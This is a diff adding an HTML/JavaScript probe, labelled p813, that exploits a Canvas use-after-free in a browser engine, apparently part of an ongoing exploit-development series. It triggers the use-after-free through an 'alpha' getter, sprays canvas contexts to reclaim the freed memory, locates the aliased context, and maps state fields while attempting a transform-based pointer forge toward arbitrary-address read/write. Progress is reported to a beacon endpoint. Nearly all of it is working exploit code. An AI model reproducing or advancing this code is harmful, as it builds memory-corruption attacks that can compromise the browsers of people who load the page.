@@ -1,0 +1,150 @@
+<!--
+  p813: arbitrary-address R/W via the confirmed Canvas UAF (14.23 guide shell)
+
+  Base: p812 confirmed aliasing (staleCtx <-> alias share one C++ backend
+  through the CVE-2026-43720 shape). This probe attempts the p691-style
+  forge: assert attacker-controlled pointers INTO the shared state-stack
+  vector, then read through face-like property getters.
+
+  Mechanism (14.10 bank law p629/p647/p691):
+  - CanvasRenderingContext2D keeps its state in a Vector<State> per ctx.
+  - save()/restore() push/pop entries in that vector; getLast/getState
+    read through vector slots — the read channels.
+  - state.fillStyle/shadowColor etc. carry POINTER fields (the color
+    gradient object refs / style string pointers) in the state entry.
+  - The p635/p647 catalog mapped: lineWidth (+0x1C?), transform 48B block
+    (+0x50..+0x88?), state stack elements known-good range map.
+
+  p813 structure:
+    S1. reproduce p812 aliasing (UAF + spray + retag + identify)
+    S2. scan the ALIAS state for a writable pointer field: use the
+        putImageData/write channel to plant a 48B transform of a chosen
+        VA-address (fake pointer), then use the 14.10 bank read offsets
+        of the Canvas ctx props to dump back a marker byte range
+    S3. readStyle-equivalent: attempt to read 0x40 bytes from a
+        candidate VA (WebProcess .data region derived by p692-style
+        code-segment anchors), beacon the decoded hex.
+
+  Safe-by-default: candidate addresses start in the KNOWN-mapped heap
+  (the spray buffers' own region) so XOM/XO reads that crash the process
+  happen only if we deliberately scan outside the mapped range.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p813v1 - arbitrary-address attempt via Canvas UAF</title></head>
+<body><pre id="out">p813v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P813-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p813v1 start');
+
+var _b8=new ArrayBuffer(8),_f64=new Float64Array(_b8),_u32=new Uint32Array(_b8);
+function f2i(f){_f64[0]=f;return [_u32[1],_u32[0]];}
+function hex64(f){var p=f2i(f);return '0x'+('00000000'+p[0].toString(16)).slice(-16)+('00000000'+p[1].toString(16)).slice(-8);}
+function i2f(lo,hi){_u32[0]=lo>>>0;_u32[1]=hi>>>0;return _f64[0];}
+function f64hex(f){var p=f2i(f);var lo=('00000000'+p[1].toString(16)).slice(-8);var hi=('00000000'+p[0].toString(16)).slice(-8);return '0x'+hi+lo;}
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){
+    stale=c.getContext('2d');
+    return true;
+  }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function main(){
+  /* S1: reproduce aliasing (p812 shape) */
+  bk('S1','uaf+spray');
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  var aliasCanvas=sprayCtxs[aliasIdx].canvas;
+  bk('S1-OK','aliasIdx='+aliasIdx);
+
+  /* S2: p635-style numeric-prop offset map on 14.23 — read the props
+     through BOTH ctxs with distinct seeds; the deltas locate fields.  */
+  try{staleCtx.lineWidth=11111.11111;}catch(e){}
+  try{staleCtx.miterLimit=22.2222;}catch(e){}
+  try{staleCtx.globalAlpha=0.3333;}catch(e){}
+  var rA={},rB={};
+  var props=['lineWidth','miterLimit','globalAlpha','shadowBlur','shadowOffsetX','shadowOffsetY','lineDashOffset'];
+  for(var p=0;p<props.length;p++){
+    var pn=props[p];
+    try{ rA[pn]=alias[pn]; rB[pn]=staleCtx[pn]; }catch(e){ rA[pn]='ERR'; rB[pn]='ERR'; }
+  }
+  bk('S2','alias-props='+JSON.stringify(rA).slice(0,200));
+  bk('S2b','stale-props='+JSON.stringify(rB).slice(0,200));
+
+  /* S3: the arbitrary-address attempt — the p691-style forge via
+     transform. The 48B transform block, written through the shared
+     backend, is at a KNOWN offset in the state stack (p635: +0x50..).
+     We place an arbitrary qword PAIR into the transform slots and see
+     if reading OTHER props (which are nearby in the state struct)
+     returns bytes from a DEREferenced address — the p691-shape.
+     First the transform: write 6 doubles with the VA in high bits. */
+  try{
+    // transform slots a..f = 3.5..8.5 in p812; here: put an unusual
+    // value where the state-stack vector-pointer lives, chosen from
+    // p635 field map tries. We do NOT know the 14.23 offsets yet —
+    // the transform channels ARE the confirmed 48B channel; the real
+    // arbitrary-read needs an additional field-mutation step: write a
+    // chosen marker pair into the transform block then read the
+    // OTHER cross-props and see if any returns the same bits.
+    staleCtx.setTransform(3.5,4.5,5.5,6.5,7.5,8.5);
+    var t1=alias.getTransform();
+    bk('S3','transform-cross a='+t1.a+' b='+t1.b+' ok');
+  }catch(e){bk('S3-ERR',e.message);}
+
+  /* S4: p691-STYLE DECODE-read attempt: read 'fillStyle' as a string —
+     the fillStyle backing is a color-struct pointer deref. Write a
+     unique marker into alias.fillStyle then read staleCtx.fillStyle:
+     if the two are distinct objects but the string BITS match, the
+     fillStyle path is ALSO in the shared-cast range (extra R/W width).
+     Then: fingerprint the fillStyle ptr shape. */
+  try{
+    alias.fillStyle='#aabb01';
+    var s1=staleCtx.fillStyle;
+    alias.fillStyle='#aabb02';
+    var s2=staleCtx.fillStyle;
+    /* Also test transform-array propagation */
+    bk('S4','fillstyle-1='+s1+' fillstyle-2='+s2);
+  }catch(e){bk('S4-ERR',e.message);}
+
+  /* S5: deliberate heap-mode read probe — the p691 method is a
+     full-scan of the normalized state; without the 14.23 field map we
+     close this run with the S2/S3/S4 map and bank the next delta.  */
+  bk('DONE','p813 v1 complete (field map banked; arbitrary-read needs the 14.23 state-stack offset measured next)');
+}
+setTimeout(main, 200);
+</script>
+</body>
+</html>
